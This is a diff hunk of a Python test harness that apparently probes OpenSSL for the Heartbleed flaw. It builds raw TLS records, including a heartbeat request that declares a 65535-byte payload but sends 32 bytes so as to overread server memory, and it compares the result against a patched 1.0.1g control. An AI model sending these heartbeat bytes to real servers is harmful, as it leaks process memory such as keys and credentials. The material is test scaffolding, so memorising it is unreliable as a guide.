@@ -631,24 +631,18 @@ P4_SECRET_MARKER = b"sovereign-p4-secret-marker"
 # parks the marker in the persistent record buffer (rbuf[17..43], below the
 # The heartbeat carries the marker IN its declared-65535 payload: the
 # vulnerable memcpy echoes the payload first (so the marker opens the reply)
-# and then overruns the 32-byte record into kilobytes of process memory —
+# and then overruns the 32-byte record into kilobytes of process memory --
 # graded by the overrun length plus the marker; the 1.0.1g control rejects
-# the oversized payload and replies nothing. The prior-connection seed hello
+# the oversized payload and replies nothing. The prior-connection hello
 # stays as the rbuf-warming differential setup (N2), not as the oracle.
-                    + bytes([0x01, 0x00, 0x00, 0x5b, 0x03, 0x01])
+P4_SECRET_RECORD = (bytes([0x16, 0x03, 0x01, 0x00, 0x2f])
+                    + bytes([0x01, 0x00, 0x00, 0x2b, 0x03, 0x01])
                     + b"P4" * 16
-                    + b"\x00"
-                    + b"\x00\x02\x00\x2f"
-                    + b"\x01\x00"
-                    + b"\x00\x30"
-                    + b"\x00\x15\x00\x2c"
-                    + b"Q" * 12 + P4_SECRET_MARKER + b"Q" * 6)
+                    + bytes([0x00, 0x00, 0x02, 0x00, 0x2f, 0x01, 0x00, 0x00, 0x00]))
 P4_HB_TXN = (b"\x18\x03\x01"
-             + b"\x00\x20"                       # record payload 32B
-             + b"\x01" + b"\xff\xff"            # heartbeat type + the overlong length
+             + b"\x00\x20"
+             + b"\x01" + b"\xff\xff"
              + P4_SECRET_MARKER + b"PPP")
-# Positive control (both legs answer this): a minimal ClientHello; the reply
-# starts with the handshake record type 0x16 0x03.
 P4_CLIENT_HELLO = (bytes([0x16, 0x03, 0x01, 0x00, 0x2f,
                           0x01, 0x00, 0x00, 0x2b, 0x03, 0x01])
                    + b"P4" * 16
